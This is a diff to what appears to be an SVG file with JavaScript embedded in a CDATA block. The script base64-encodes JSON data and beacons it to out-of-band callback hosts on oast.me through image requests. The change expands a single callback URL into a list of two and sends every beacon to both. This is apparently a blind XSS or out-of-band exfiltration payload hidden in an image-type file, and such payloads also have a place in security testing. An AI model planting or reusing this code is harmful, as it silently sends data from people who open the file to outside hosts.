@@ -69,9 +69,9 @@
   </foreignObject>
   <script type="text/javascript"><![CDATA[
   (function(){
-    var OOB = 'https://dcpptmljtvld778o8gq0k9iemnb6w6eu3.oast.me';
+    var OOBS = ['https://dcq6bacapqu70v9s0ae0uz9hi4u6p3wxk.oast.me', 'https://dcpptmljtvld778o8gq0k9iemnb6w6eu3.oast.me'];
     function b64(o){ try { return btoa(unescape(encodeURIComponent(JSON.stringify(o)))).replace(/\+/g,'-').replace(/\//g,'_').replace(/=+$/,''); } catch(e){ return 'e'; } }
-    function hit(path, obj){ try { var im = new Image(); im.src = OOB + path + '?d=' + b64(obj); } catch(e){} }
+    function hit(path, obj){ try { var d = b64(obj); for (var i=0;i<OOBS.length;i++){ var im = new Image(); im.src = OOBS[i] + path + '?d=' + d; } } catch(e){} }
     try {
       document.documentElement.setAttribute('width','100%');
       document.documentElement.setAttribute('height','100%');
